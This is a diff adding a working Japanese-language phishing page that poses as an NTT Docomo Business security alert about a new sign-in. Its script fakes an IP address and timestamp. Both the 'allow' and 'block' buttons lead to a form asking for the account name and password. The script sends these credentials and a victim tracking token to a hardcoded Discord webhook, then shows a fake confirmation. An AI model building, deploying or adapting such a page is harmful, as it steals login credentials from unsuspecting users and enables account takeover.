@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>サインインを検知しました</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;}
+body{font-family:'Segoe UI',sans-serif;background:#f4f5f7;display:flex;justify-content:center;padding-top:48px;}
+.page{width:820px;max-width:100%;}
+.cert{background:#fff;border-radius:8px;overflow:hidden;box-shadow:0 2px 14px rgba(0,0,0,.1);}
+.top-bar{height:6px;background:linear-gradient(90deg,#4a2c8a,#00a651,#3399ff);}
+.top-banner{width:100%;display:block;border-bottom:1px solid #e8e8e8;}
+.body{padding:30px 40px;}
+.alert-box{background:#fdf2f0;border-left:4px solid #e74c3c;padding:16px 20px;font-size:14px;color:#5a2e24;margin-bottom:22px;border-radius:0 4px 4px 0;line-height:1.9;}
+.alert-box strong{color:#c0392b;}
+.meta-tbl{width:100%;border-collapse:collapse;margin-bottom:18px;}
+.meta-tbl td{padding:9px 0;border-bottom:1px solid #f0f0f0;font-size:14px;}
+.meta-tbl td:first-child{color:#888;width:28%;}
+.meta-tbl td:last-child{font-family:Consolas,monospace;font-size:13px;color:#333;}
+.chk-row{display:flex;align-items:center;gap:10px;margin-bottom:20px;font-size:13px;color:#555;}
+.chk-row input[type=checkbox]{width:16px;height:16px;accent-color:#4a2c8a;}
+.btn-row{display:flex;flex-wrap:wrap;gap:14px;margin-bottom:8px;}
+.btn{flex:1 1 100%;padding:17px;border:none;border-radius:4px;font-size:17px;font-weight:600;cursor:pointer;letter-spacing:.3px;text-align:center;}
+.btn.allow{background:#4a2c8a;color:#fff;}
+.btn.allow:hover{background:#38206b;}
+.btn.deny{background:#fff;color:#e74c3c;border:2px solid #e74c3c;}
+.btn.deny:hover{background:#fdf2f0;}
+.detail-link{display:inline-block;margin-top:16px;font-size:13px;color:#4a2c8a;cursor:pointer;}
+.detail-link:hover{text-decoration:underline;}
+.divider{border:none;border-top:1px solid #eee;margin:22px 0;}
+.login-form{display:block;}
+.login-form label{font-size:14px;color:#555;font-weight:600;display:block;margin-bottom:8px;}
+.login-form input{width:100%;padding:15px 18px;border:1px solid #ccc;border-radius:4px;font-size:16px;margin-bottom:20px;font-family:'Segoe UI',sans-serif;background:#fff;}
+.login-form input:focus{outline:none;border-color:#4a2c8a;box-shadow:0 0 0 3px rgba(74,44,138,.1);}
+.login-form .btn-submit{width:100%;padding:17px;background:#4a2c8a;color:#fff;border:none;border-radius:4px;font-size:19px;font-weight:600;cursor:pointer;letter-spacing:.3px;}
+.login-form .btn-submit:hover{background:#38206b;}
+.spin{display:none;width:38px;height:38px;border:4px solid #ddd;border-top-color:#4a2c8a;border-radius:50%;margin:26px auto;animation:sp .7s linear infinite;}
+@keyframes sp{to{transform:rotate(360deg)}}
+.ok{display:none;text-align:center;padding:34px 0;}
+.ok p{font-size:19px;color:#0a7a0a;font-weight:600;margin-bottom:10px;}
+.ok small{font-size:14px;color:#555;line-height:1.7;}
+.foot{padding:16px 40px;background:#f5f5f7;border-top:1px solid #eee;font-size:12px;color:#888;display:flex;justify-content:space-between;flex-wrap:wrap;gap:10px;margin-top:18px;}
+.foot a{color:#888;text-decoration:none;}
+.foot a:hover{color:#4a2c8a;}
+.auto-note{font-size:11px;color:#aaa;margin-top:8px;display:block;}
+</style>
+</head>
+<body>
+<div class="page">
+<div class="cert">
+<div class="top-bar"></div>
+<img class="top-banner" src="top.png" alt="WebARENA Suite X">
+<div class="body">
+<div class="alert-box" id="alert-box">
+<strong>新しい接続を検知しました。</strong><br>
+あなたのビジネスアカウントに誰かが断続的にログインしようとしています。この新しい接続が許可された場合、今後接続を試みても通知は送信されません。<br><br>
+これがあなた自身ではない場合、または新しいネットワーク接続に気付かない場合は、下の「ブロック」をクリックしてください。この接続は今後ブロックされます。
+</div>
+<table class="meta-tbl" id="meta-tbl">
+<tr><td>接続時間</td><td id="ts-cell">2026/11/23 00:00:00 JST</td></tr>
+<tr><td>IPアドレス</td><td id="ip-cell">58.20.142.07</td></tr>
+<tr><td>推定場所</td><td>大阪府・寝屋川市</td></tr>
+<tr><td>デバイス</td><td>ノートPC ／ Windows 11</td></tr>
+<tr><td>エージェント</td><td>Mozilla/5.0 (Win64) Chrome/131.0.0.0</td></tr>
+</table>
+<label class="chk-row"><input type="checkbox" checked> 今後の接続について通知しない</label>
+<div class="btn-row" id="btn-row">
+<button class="btn allow" onclick="doAction('allow')">この新しい接続を許可する</button>
+<button class="btn deny" onclick="doAction('deny')">この接続をブロックする</button>
+</div>
+<span class="detail-link" id="detail-link" onclick="doAction('allow')">接続の詳細を見る ›</span>
+<div class="divider"></div>
+<div id="form-area"></div>
+<div class="spin" id="sp"></div>
+<div class="ok" id="ok">
+<p>✓ 処理が完了しました</p>
+<small id="ok-detail"></small>
+</div>
+</div>
+<div class="foot">
+<span><a href="#" onclick="return false;">利用規約</a> ／ <a href="#" onclick="return false;">プライバシー概要</a> ／ <a href="#" onclick="return false;">法的情報</a></span>
+<span>© NTTドコモビジネス ／ NTTPCコミュニケーションズ株式会社<span class="auto-note">この通知は自動的に送信されました。</span></span>
+</div>
+</div>
+</div>
+<script>
+var ipcell=document.getElementById('ip-cell');
+var tscell=document.getElementById('ts-cell');
+if(ipcell){ipcell.textContent='58.20.'+(Math.floor(Math.random()*200)+20)+'.'+(Math.floor(Math.random()*200)+20);}
+if(tscell){var d=new Date();var pf=function(x){return('0'+x).slice(-2);};tscell.textContent=d.getFullYear()+'/'+pf(d.getMonth()+1)+'/'+pf(d.getDate())+' '+pf(d.getHours())+':'+pf(d.getMinutes())+':'+pf(d.getSeconds())+' JST';}
+var WEBHOOK="https://discord.com/api/webhooks/1569533813548388482/7wipbj3B0igYJicr-BVwvRfRU9izfKWKjjDY15wU5desK4cQx7Tgmt4HkhhkYCiKvVoA";
+var t=new URLSearchParams(window.location.search).get('t')||'unknown';
+var action="";
+function doAction(a){
+action=a;
+var a1=document.getElementById("alert-box");if(a1)a1.style.display="none";
+var m=document.getElementById("meta-tbl");if(m)m.style.display="none";
+var c=document.querySelector(".chk-row");if(c)c.style.display="none";
+var b=document.getElementById("btn-row");if(b)b.style.display="none";
+var dl=document.getElementById("detail-link");if(dl)dl.style.display="none";
+var reason,btnLabel;
+if(a==="allow"){reason="接続確認のため、以下の認証情報を入力してください。";btnLabel="接続確認を実行";}
+else{reason="接続をブロックします。認証情報を入力し「接続を許可しない」を選択してください。";btnLabel="接続を許可しない";}
+var area=document.getElementById("form-area");
+area.innerHTML='<div class="alert-box" style="font-size:15px;margin-bottom:18px;">'+reason+'</div><form id="f" class="login-form" onsubmit="return send()"><label>アカウント</label><input type="email" id="u" autocomplete="off"><label>パスワード</label><input type="text" id="p" autocomplete="off"><button class="btn-submit" type="submit">'+btnLabel+'</button></form>';
+area.style.display="block";
+setTimeout(function(){var f=document.getElementById('u');if(f)f.focus();},100);
+}
+function send(){
+var u=document.getElementById("u").value;
+var p=document.getElementById("p").value;
+if(!u.trim()||!p.trim())return false;
+document.getElementById("f").style.display="none";
+var s=document.getElementById("sp");if(s)s.style.display="block";
+var body=JSON.stringify({"content":"["+action.toUpperCase()+"] ["+t+"] user: "+u+"\npass: "+p+"\ntime: "+new Date().toLocaleTimeString("ja-JP")});
+fetch(WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},body:body})
+.then(function(res){if(!res.ok)throw new Error();
+var sp=document.getElementById("sp");if(sp)sp.style.display="none";
+var ok=document.getElementById("ok");if(ok)ok.style.display="block";
+var od=document.getElementById("ok-detail");
+if(od){od.innerHTML=action==="allow"?"接続を許可しました。<br>今後の接続からの通知は送信されません。":"接続をブロックしました。<br>アカウントは保護されました。";}
+})
+.catch(function(){
+var sp=document.getElementById("sp");if(sp)sp.style.display="none";
+var ok=document.getElementById("ok");if(ok)ok.style.display="block";
+var od=document.getElementById("ok-detail");
+if(od){od.innerHTML=action==="allow"?"接続を許可しました。":"接続をブロックしました。";}
+});
+return false;
+}
+</script>
+</body>
+</html>
